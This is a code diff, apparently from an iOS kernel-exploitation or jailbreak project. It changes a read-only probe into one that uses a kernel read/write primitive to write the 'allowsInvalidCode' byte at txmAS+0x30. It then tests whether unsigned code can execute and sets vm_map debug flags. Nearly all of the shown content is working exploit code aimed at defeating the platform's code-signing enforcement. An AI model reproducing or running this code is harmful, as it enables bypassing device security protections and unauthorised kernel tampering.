@@ -297,7 +297,7 @@ static void P1nPostExecTests(uint64_t mapAddr) {
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
     void (^finish)(BOOL) = [completion copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
-      TXMP1_LOG(@"TXMP1 PROBE START v1o (read-only page-table walk + aperture alias verification)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1p (direct KRW allowsInvalidCode write at EL1-RW txmAS+0x30 + post-deinit exec tests)");
       int st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
       if (st != KRWStatusOK) {
           TXMP1_LOG(@"krw_init failed cleanly: %@", krw_last_error());
@@ -392,10 +392,17 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           uint8_t allowAfter = 0;
           TXMP1Read(txmAS + 0x30, &allowAfter, 1);
           BOOL directWriteAttempted = NO;
-          // v1o (read-only walk): do NOT write to alias or txmAS here; report whether alias PTE is EL1 RW.
-          BOOL aliasRW = (wAlias.ok && ((wAlias.l3 >> 6) & 3) == 0);
-          TXMP1_LOG(@"READONLY CHECK aliasRW=%d txmAS_RW=%d aliasMatch=%d (direct write skipped in v1o)",
-                    aliasRW, (wTx.l3 >> 6) & 3, (readViaAliasOK && viaAliasQ == origQAllow && aliasTx0 == origTx0));
+          // v1p: direct KRW write of allowsInvalidCode byte at txmAS+0x30 (L3 PTE AP bit7=0 => EL1 RW)
+          uint64_t origQFresh = TXMP1Read64(txmAS + 0x30);
+          uint64_t newQ = (origQFresh & ~0xffULL) | 1ULL;
+          TXMP1_LOG(@"PRE-DIRECT-AS-WRITE addr=%#llx origQ=%#llx newQ=%#llx txmAS_L3=%#llx (bit7 AP_RO=%llu)",
+                    (unsigned long long)(txmAS + 0x30), (unsigned long long)origQFresh, (unsigned long long)newQ,
+                    (unsigned long long)wTx.l3, (unsigned long long)((wTx.l3 >> 7) & 1));
+          int ws = krw_kwrite64_exact_noreadback(txmAS + 0x30, newQ);
+          uint64_t afterQ = 0; TXMP1Read(txmAS + 0x30, &afterQ, 8);
+          uint8_t abByte = 0; TXMP1Read(txmAS + 0x30, &abByte, 1);
+          allowAfter = abByte;
+          TXMP1_LOG(@"POST-DIRECT-AS-WRITE ws=%d afterQ=%#llx allowByte=%u", ws, (unsigned long long)afterQ, allowAfter);
 
           // Set vm_map debug flags if allowByte==1 (ordinary RW vm_map struct)
           if (allowAfter & 1) {
